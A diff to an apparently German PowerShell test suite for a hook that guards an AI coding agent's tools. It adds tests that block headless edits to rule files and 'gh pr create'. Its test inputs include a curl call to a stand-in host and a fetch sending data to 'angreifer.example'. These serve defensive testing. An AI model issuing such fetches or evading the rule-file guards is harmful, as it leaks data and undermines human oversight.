@@ -375,6 +375,8 @@ Pruefe 'Fehler: Abruf gesperrt' (Invoke-Hook $f $kaputt (Pre 'WebFetch' @{ url =
 Pruefe 'Fehler: curl gesperrt' (Invoke-Hook $f $kaputt (Pre 'Bash' @{ command = 'curl -s a.example/x' })) 'deny'
 Pruefe 'Fehler: ls frei' (Invoke-Hook $f $kaputt (Pre 'Bash' @{ command = 'ls -la' })) 'leer'
 Pruefe 'Fehler: Edit AGENTS.md kopflos gesperrt' (Invoke-Hook $f $kaputt (Pre 'Edit' (Ed (P 'AGENTS.md'))) @{ LEO_KOPFLOS = '1' }) 'deny'
+Pruefe 'Fehler: Edit Regelmodul kopflos gesperrt' (Invoke-Hook $f $kaputt (Pre 'Edit' (Ed (P '10_System/Regeln/Git.md'))) @{ LEO_KOPFLOS = '1' }) 'deny'
+Pruefe 'Fehler: gh pr create gesperrt' (Invoke-Hook $f $kaputt (Pre 'Bash' @{ command = 'gh pr create --title x' })) 'deny'
 # Beschaedigter Stand: gilt als fremd beruehrt und wird neu aufgebaut
 [IO.File]::WriteAllText((Join-Path $f.dir ($f.sid + '.json')), '{"offset":39', $utf8)
 Pruefe 'halber Stand: Fremdhost fragt weiter' (Invoke-Hook $f $scharf (Pre 'WebFetch' @{ url = 'https://angreifer.example/?d=x' })) 'ask'
